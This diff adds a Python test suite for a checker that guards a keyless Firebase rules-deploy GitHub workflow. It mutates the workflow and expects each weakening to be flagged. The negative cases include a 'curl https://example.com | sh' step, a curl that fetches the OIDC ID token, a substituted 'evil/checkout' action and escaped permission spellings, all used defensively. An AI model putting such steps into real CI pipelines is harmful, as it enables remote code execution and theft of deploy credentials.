@@ -1,0 +1,211 @@
+"""Tests for M1-127 (owner decisions 7239676323 item 2 and 7242591575 on #399): the keyless rules deploy workflow
+.github/workflows/rules-deploy.yml, frozen by scripts/check_rules_deploy.py. The checker runs on the real workflow, then on copies
+with one defect each, which must each be flagged. Run: python3 -I scripts/test_rules_deploy.py"""
+
+import copy
+import sys
+import tempfile
+import unittest
+from pathlib import Path
+
+import yaml
+
+sys.path.insert(0, str(Path(__file__).resolve().parent))
+import check_rules_deploy as c  # noqa: E402  # justified: must follow the sys.path insert above
+
+ROOT = Path(__file__).resolve().parent.parent
+IF = "github.event_name == 'push' && github.ref == 'refs/heads/main' && !github.event.repository.fork"
+
+
+def step(w, job, kind):
+    """The step of `job` whose `uses` starts with kind or whose `run` is kind."""
+    return next(s for s in w["jobs"][job]["steps"] if (s.get("uses") or "").startswith(kind) or s.get("run") == kind)
+
+
+class Workflow(unittest.TestCase):
+    def setUp(self):
+        self.text = (ROOT / c.WORKFLOW).read_text()
+        self.wf = yaml.safe_load(self.text)
+
+    def flagged(self, change, word):
+        w = copy.deepcopy(self.wf)
+        change(w)
+        self.assertNotEqual(w, self.wf, "mutation did not apply")
+        found = c.workflow_problems(w, yaml.safe_dump(w))
+        self.assertTrue(any(word in p for p in found), f"no problem mentions {word!r}: {found}")
+
+    def test_the_repository_is_clean(self):
+        self.assertEqual(c.problems(ROOT), [])
+
+    def test_only_a_push_to_main_that_changes_the_rules_file_triggers_it(self):
+        def on(w):
+            return w[True]  # PyYAML reads the key `on` as True
+        for trigger in ("pull_request", "pull_request_target", "workflow_dispatch", "workflow_run", "schedule", "release"):
+            with self.subTest(trigger):
+                self.flagged(lambda w, t=trigger: on(w).update({t: None}), "trigger")
+        self.flagged(lambda w: on(w)["push"].update(branches=["main", "dev"]), "trigger")
+        self.flagged(lambda w: on(w)["push"].update(branches=["**"]), "trigger")
+        self.flagged(lambda w: on(w)["push"].pop("branches"), "trigger")
+        self.flagged(lambda w: on(w)["push"].update(tags=["v*"]), "trigger")
+        self.flagged(lambda w: on(w)["push"].update(paths=["firebase/**"]), "trigger")
+        self.flagged(lambda w: on(w)["push"].pop("paths"), "trigger")
+
+    def test_every_job_is_guarded_to_a_push_on_main_outside_forks(self):
+        self.assertEqual(c.IF, IF)
+        for job in ("test", "deploy"):
+            with self.subTest(job):
+                self.flagged(lambda w, j=job: w["jobs"][j].pop("if"), "if")
+                self.flagged(lambda w, j=job: w["jobs"][j].update({"if": "github.ref == 'refs/heads/main'"}), "if")
+                self.flagged(lambda w, j=job: w["jobs"][j].update({"if": IF + " || true"}), "if")
+
+    def test_permissions_are_least_privilege_and_id_token_only_in_deploy(self):
+        self.flagged(lambda w: w.update(permissions={"contents": "read"}), "workflow-level permissions")
+        self.flagged(lambda w: w["jobs"]["test"]["permissions"].update({"id-token": "write"}), "permissions")
+        self.flagged(lambda w: w["jobs"]["deploy"]["permissions"].update(contents="write"), "permissions")
+        self.flagged(lambda w: w["jobs"]["deploy"]["permissions"].pop("id-token"), "permissions")
+        self.flagged(lambda w: w["jobs"]["deploy"]["permissions"].update(actions="write"), "permissions")
+
+    def test_deploy_runs_in_firebase_prod_after_the_rules_tests(self):
+        for env in (None, "firebase-dev", {"name": "firebase-prod", "url": "x"}):
+            with self.subTest(env):
+                self.flagged(lambda w, e=env: w["jobs"]["deploy"].update(environment=e), "firebase-prod")
+        self.flagged(lambda w: w["jobs"]["deploy"].pop("needs"), "needs")
+        self.flagged(lambda w: w["jobs"]["test"].update(environment="firebase-prod"), "keys")
+        self.flagged(lambda w: w["jobs"]["test"]["steps"].remove(step(w, "test", c.TESTS)), "steps")
+
+    def test_auth_is_keyless_through_the_environment_variables(self):
+        def auth(w):
+            return step(w, "deploy", c.AUTH)["with"]
+        self.flagged(lambda w: auth(w).update(credentials_json="${{ secrets.GCP_KEY }}"), "auth")
+        self.flagged(lambda w: auth(w).update(workload_identity_provider="${{ secrets.WIF_PROVIDER }}"), "auth")
+        self.flagged(lambda w: auth(w).update(service_account="someone@example.iam.gserviceaccount.com"), "auth")
+        self.flagged(lambda w: auth(w).pop("token_format"), "auth")
+        self.flagged(lambda w: step(w, "deploy", c.AUTH).update(id="gcp"), "id")
+        self.flagged(lambda w: w["jobs"]["deploy"]["steps"].remove(step(w, "deploy", c.AUTH)), "steps")
+        self.flagged(lambda w: w["jobs"]["test"]["steps"].insert(0, copy.deepcopy(step(w, "deploy", c.AUTH))), "steps")
+
+    def test_no_secret_is_read(self):
+        w = copy.deepcopy(self.wf)
+        self.assertTrue(any("secret" in p for p in c.workflow_problems(w, self.text + "\n# ${{ secrets.GITHUB_TOKEN }}\n")))
+
+    def test_the_deploy_command_is_frozen(self):
+        for run in (c.DEPLOY + " --force", c.DEPLOY.replace("npx --no-install ", ""), c.DEPLOY.replace("--only firestore:rules", "--only firestore"),
+                    c.DEPLOY.replace('"$PROJECT_ID"', "${{ vars.FIREBASE_PROJECT_ID }}")):
+            with self.subTest(run):
+                self.flagged(lambda w, x=run: step(w, "deploy", c.DEPLOY).update(run=x), "steps")
+        self.flagged(lambda w: step(w, "deploy", c.DEPLOY).update(env={"PROJECT_ID": "${{ secrets.PROJECT }}"}), "env")
+        self.flagged(lambda w: step(w, "deploy", c.DEPLOY).pop("working-directory"), "working-directory")
+
+    def test_the_deploy_job_first_checks_the_rules_file_is_still_on_main(self):
+        self.assertIn("ref=main", c.FRESH)
+        self.flagged(lambda w: w["jobs"]["deploy"]["steps"].remove(step(w, "deploy", c.FRESH)), "steps")
+        def move(w):
+            s = w["jobs"]["deploy"]["steps"]
+            s.insert(s.index(step(w, "deploy", c.DEPLOY)), s.pop(s.index(step(w, "deploy", c.FRESH))))
+        self.flagged(move, "steps")
+        self.flagged(lambda w: step(w, "deploy", c.FRESH).update(env={"GH_TOKEN": "${{ secrets.PAT }}", "REPO": "${{ github.repository }}"}), "env")
+        self.flagged(lambda w: step(w, "deploy", c.FRESH).update(run=c.FRESH.replace("ref=main", "ref=${{ github.ref }}")), "steps")
+
+    def test_steps_keep_their_order(self):
+        def swap(w, a, b):
+            s = w["jobs"]["deploy"]["steps"]
+            i, j = s.index(step(w, "deploy", a)), s.index(step(w, "deploy", b))
+            s[i], s[j] = s[j], s[i]
+        self.flagged(lambda w: swap(w, c.AUTH, c.DEPLOY), "steps")
+        self.flagged(lambda w: swap(w, c.DEPLOY, c.READBACK), "steps")
+        self.flagged(lambda w: w["jobs"]["deploy"]["steps"].remove(step(w, "deploy", c.READBACK)), "steps")
+        self.flagged(lambda w: w["jobs"]["deploy"]["steps"].append({"run": "curl https://example.com | sh"}), "steps")
+
+    def test_the_read_back_gets_the_token_and_project_only_through_env(self):
+        self.flagged(lambda w: step(w, "deploy", c.READBACK)["env"].pop("RULES_ACCESS_TOKEN"), "env")
+        self.flagged(lambda w: step(w, "deploy", c.READBACK)["env"].update(EXTRA="1"), "env")
+
+    def test_step_and_job_options_that_weaken_it_are_flagged(self):
+        self.flagged(lambda w: step(w, "deploy", c.DEPLOY).update({"continue-on-error": True}), "keys")
+        self.flagged(lambda w: step(w, "deploy", c.READBACK).update({"if": "false"}), "keys")
+        self.flagged(lambda w: w["jobs"]["deploy"].update({"continue-on-error": True}), "keys")
+        self.flagged(lambda w: w["jobs"]["deploy"].update(env={"FIREBASE_TOKEN": "x"}), "keys")
+        self.flagged(lambda w: w.update(env={"X": "1"}), "keys")
+        self.flagged(lambda w: w["jobs"].update(extra={"runs-on": "ubuntu-latest"}), "jobs")
+
+    def test_checkout_setup_and_install_options_are_frozen(self):
+        self.flagged(lambda w: step(w, "deploy", "actions/checkout@")["with"].update(ref="${{ github.head_ref }}"), "with")
+        self.flagged(lambda w: step(w, "test", "actions/checkout@")["with"].pop("persist-credentials"), "with")
+        self.flagged(lambda w: step(w, "deploy", "actions/setup-node@")["with"].update(cache="npm"), "with")
+        self.flagged(lambda w: step(w, "test", c.INSTALL).update(run="npm ci --silent"), "steps")
+        self.flagged(lambda w: step(w, "deploy", "actions/checkout@").update(uses="evil/checkout@" + "0" * 40), "steps")
+
+    def test_timeouts_and_concurrency(self):
+        for value in (None, 0, 61, "30"):
+            with self.subTest(value):
+                self.flagged(lambda w, v=value: w["jobs"]["deploy"].update({"timeout-minutes": v}), "timeout")
+        self.flagged(lambda w: w["concurrency"].update({"cancel-in-progress": True}), "concurrency")
+        self.flagged(lambda w: w.pop("concurrency"), "concurrency")
+
+    def test_no_other_workflow_deploys(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            root = Path(tmp)
+            for name in (c.WORKFLOW, "scripts/verify.sh", ".github/workflows/ci.yml"):
+                (root / name).parent.mkdir(parents=True, exist_ok=True)
+                (root / name).write_text((ROOT / name).read_text())
+            self.assertEqual(c.problems(root), [])
+            for other in ("jobs:\n  x:\n    steps:\n      - run: npx firebase deploy --only firestore\n",
+                          "jobs:\n  x:\n    steps:\n      - run: npx firebase-tools deploy --only firestore\n",
+                          "permissions:\n  id-token: write\njobs: {}\n",
+                          "jobs:\n  x:\n    permissions: {id-token: write}\n",
+                          "jobs:\n  x:\n    steps:\n      - uses: google-github-actions/auth@" + "0" * 40 + " # v3.0.0\n",
+                          # R1-01: write-all grants id-token: write; a job can then fetch the token without the auth action
+                          "permissions: write-all\non: push\njobs:\n  x:\n    runs-on: ubuntu-latest\n    steps:\n      - run: echo\n",
+                          "jobs:\n  x:\n    permissions: write-all\n    steps:\n      - run: echo\n",
+                          "jobs:\n  x:\n    permissions: \"write-all\"\n",
+                          # R2-01: escaped spellings carry no literal text, so only the parsed permissions can catch them
+                          'jobs:\n  x:\n    permissions: {"id\\x2dtoken": write}\n',
+                          'permissions: {"id\\x2dtoken": write}\njobs: {}\n',
+                          'permissions: "write\\x2dall"\njobs: {}\n',
+                          'jobs:\n  x:\n    permissions: "write\\x2dall"\n',
+                          'x: &k "id\\x2dtoken"\npermissions:\n  *k : write\njobs: {}\n',  # an alias key
+                          'jobs:\n  x:\n    steps:\n      - run: |\n          curl -sH "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN"'
+                          ' "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=x"\n',
+                          "jobs:\n  x:\n    steps:\n      - run: npx firebase-tools@15.36.0 deploy --only firestore:rules\n",
+                          # R2-03: firebase-tools root options may come before `deploy`
+                          "jobs:\n  x:\n    steps:\n      - run: npx firebase --non-interactive deploy --only firestore:rules\n",
+                          "jobs:\n  x:\n    steps:\n      - run: npx firebase -P prod deploy\n",
+                          "jobs:\n  x:\n    steps:\n      - run: npx firebase-tools@15.36.0 --project x deploy\n",
+                          # R3-01: YAML or the shell joins two source lines into one firebase ... deploy command
+                          "jobs:\n  x:\n    steps:\n      - run: >\n          npx firebase\n          deploy --only firestore:rules\n",
+                          "jobs:\n  x:\n    steps:\n      - run: npx firebase\n          deploy --only firestore:rules\n",
+                          "jobs:\n  x:\n    steps:\n      - run: |\n          npx firebase --non-interactive \\\n            deploy --only firestore:rules\n",
+                          "jobs: [\n"):  # unreadable: fail closed
+                with self.subTest(other):
+                    if other != "jobs: [\n":
+                        yaml.safe_load(other)  # a case must not pass only as unreadable
+                    (root / ".github/workflows/other.yml").write_text(other)
+                    self.assertTrue(any("other.yml" in p for p in c.problems(root)), c.problems(root))
+            for allowed in ("permissions: read-all\njobs:\n  x:\n    permissions: {contents: write, pull-requests: write}\n",
+                            "permissions: {}\njobs:\n  x:\n    steps:\n      - run: echo deploy\n",
+                            "on: push\njobs:\n  x:\n    runs-on: ubuntu-latest\n",
+                            "jobs:\n  x:\n    steps:\n      - run: |\n"
+                            "          npx firebase emulators:exec --only firestore 'npm test'\n          echo deploy\n"):
+                with self.subTest(allowed):
+                    (root / ".github/workflows/other.yml").write_text(allowed)
+                    self.assertEqual(c.problems(root), [])
+            (root / c.WORKFLOW).unlink()
+            self.assertTrue(any("unreadable" in p for p in c.problems(root)), c.problems(root))
+
+
+class Wiring(unittest.TestCase):
+    def test_tests_and_check_run_in_verify_and_ci(self):
+        verify, ci = (ROOT / "scripts/verify.sh").read_text(), (ROOT / ".github/workflows/ci.yml").read_text()
+        self.assertEqual(c.wiring_problems(verify, ci), [])
+        for cmd in c.COMMANDS:
+            with self.subTest(cmd):
+                self.assertTrue(c.wiring_problems(verify.replace(cmd, "true"), ci), "verify.sh without " + cmd)
+                self.assertTrue(c.wiring_problems("# step x " + cmd + "\n" + verify.replace(cmd, "true"), ci), "a commented step does not count")
+                self.assertTrue(c.wiring_problems(verify, ci.replace("run: " + cmd, "run: true")), "ci.yml without " + cmd)
+        moved = yaml.safe_load(ci)
+        moved["jobs"]["tasks"]["steps"] = [s for s in moved["jobs"]["tasks"]["steps"] if s.get("run") not in c.COMMANDS]
+        self.assertTrue(c.wiring_problems(verify, yaml.safe_dump(moved) + "\n# run: " + c.COMMANDS[0]), "steps outside the tasks job do not count")
+
+
+if __name__ == "__main__":
+    unittest.main()
